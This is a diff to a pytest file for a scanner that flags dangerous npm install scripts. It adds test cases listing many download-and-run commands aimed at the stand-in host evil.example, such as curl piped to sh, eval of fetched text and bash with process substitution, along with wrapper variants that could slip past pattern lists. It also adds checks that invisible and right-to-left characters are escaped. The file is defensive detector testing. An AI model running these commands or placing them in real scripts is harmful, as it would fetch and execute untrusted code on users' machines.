@@ -76,6 +76,62 @@ def test_each_dangerous_pattern_is_flagged_with_the_exact_script_line(line: str,
     assert f'postinstall runs "{line}"' in flags[0].reason  # the exact line, so a person can judge it
 
 
+# ---------- more ways to say the same dangerous thing (found by review; a pattern list is never complete) ----------
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "node -pe \"require('https').get('https://evil.example/p')\"",                # node -pe
+        "curl http://evil.example/x.sh | sudo -E bash",                                 # sudo with an option
+        "curl http://evil.example/x.sh | env X=1 bash",                                 # env with an assignment
+        "curl http://evil.example/x.sh | exec sh",                                      # exec
+        "curl http://evil.example/x.sh | nohup sh",                                     # nohup
+        "curl http://evil.example/x.sh | xargs sh",                                     # xargs
+        "curl http://evil.example/x.sh | sudo env X=1 nohup bash",                      # several wrappers
+        "curl -s http://evil.example/x.sh 2>&1 | sh",                                   # a redirect is not a separator
+        "eval $(curl -s http://evil.example/x.sh)",
+        'eval "$(wget -qO- http://evil.example/x.sh)"',
+        "eval `curl -s http://evil.example/x.sh`",
+        "source <(curl -s http://evil.example/x.sh)",
+        ". <(curl -s http://evil.example/x.sh)",
+        "bash <(curl -s http://evil.example/x.sh)",
+        "sudo bash <(wget -qO- http://evil.example/x.sh)",
+        "source $(curl -s http://evil.example/x.sh)",
+        "curl -o x http://evil.example/x & ./x",                                        # a single & separates commands
+        "curl -o x http://evil.example/x && source x",
+        "curl -o x http://evil.example/x && . x",
+        "curl -o /tmp/x http://evil.example/x && /tmp/x",                               # an absolute path
+        "curl -o x http://evil.example/x && ~/x",
+        "curl -o x http://evil.example/x && sudo -E ./x",
+        "curl -o x http://evil.example/x; env X=1 node x",
+        "curl -o x http://evil.example/x && nohup ./x",
+        "curl -o x http://evil.example/x && exec bash x",
+        "curl -o x http://evil.example/x && /usr/bin/python3 x",
+    ],
+)
+def test_more_spellings_of_remote_code_are_flagged(line: str) -> None:
+    flags = dangerous_install_script(card({"postinstall": line}))
+
+    assert len(flags) == 1 and flags[0].points >= config.SCRIPT_POINTS_DOWNLOAD_AND_RUN, line
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "echo a & echo b",
+        "node build.js 2>&1 | tee build.log",
+        "sudo -E npm rebuild",
+        "env NODE_ENV=production node-gyp rebuild",
+        "source ./env.sh",                                      # no download first
+        "curl --version",
+        "node -pe \"process.version\"",                        # node -pe without a web address
+        "echo 'see https://example.com' && node install.js",
+    ],
+)
+def test_the_wider_patterns_do_not_flag_plain_lines(line: str) -> None:
+    assert dangerous_install_script(card({"postinstall": line})) == []
+
+
 def test_one_flag_per_package_with_the_worst_points_and_every_script_listed() -> None:
     flags = dangerous_install_script(card({
         "preinstall": "node -e \"eval(process.env.X)\"",
@@ -122,10 +178,35 @@ def test_hostile_script_text_is_shown_as_cut_plain_text_and_never_run() -> None:
 
 def test_printable_cuts_long_text_and_replaces_control_characters() -> None:
     assert printable("a\nb\tc") == "a b c"
+    assert printable("a\x1bb") == "a\\u001bb"
     assert len(printable("x" * 1000)) == config.SCRIPT_REASON_MAX_CHARS + 3
 
 
-@pytest.mark.parametrize("repeated", ["curl ", "wget ", "powershell ", "base64 -d ", "node -e ", "curl -o x && "])
+@pytest.mark.parametrize(
+    "character, shown",
+    [
+        ("\u202e", "\\u202e"),             # right-to-left override: could make the line read backwards
+        ("\u200b", "\\u200b"),             # zero-width space
+        ("\ufeff", "\\ufeff"),             # byte order mark
+        ("\x85", "\\u0085"),               # a C1 control (next line)
+        ("\u2028", "\\u2028"),             # line separator
+        ("\ud800", "\\ud800"),             # a lone surrogate (cannot even be saved as UTF-8)
+        ("\U000e0001", "\\U000e0001"),     # an invisible "tag" character outside the basic range
+    ],
+)
+def test_invisible_and_right_to_left_characters_are_shown_as_visible_escapes(character: str, shown: str) -> None:
+    assert printable(f"curl x{character}| sh") == f"curl x{shown}| sh"
+    reason = dangerous_install_script(card({"postinstall": f"curl http://evil.example/x.sh {character}| sh"}))[0].reason
+    assert character not in reason and shown in reason
+    reason.encode("utf-8")  # always savable: no lone surrogate survives
+
+
+def test_ordinary_unicode_text_is_shown_unchanged() -> None:
+    assert printable("echo café 日本語 ✓") == "echo café 日本語 ✓"
+
+
+@pytest.mark.parametrize("repeated", ["curl ", "wget ", "powershell ", "base64 -d ", "node -e ", "curl -o x && ",
+                                      "sudo ", "env X=1 ", "xargs ", "& ", "<(curl ", "$(curl ", "eval ", "source ", ". ", "node -pe ", "\u202e", "curl x | sudo -E "])
 def test_a_hostile_script_cannot_make_the_checks_slow(repeated: str) -> None:
     script = (repeated * (config.MAX_SCRIPT_TEXT_LENGTH // len(repeated)))[: config.MAX_SCRIPT_TEXT_LENGTH]
     started = time.perf_counter()
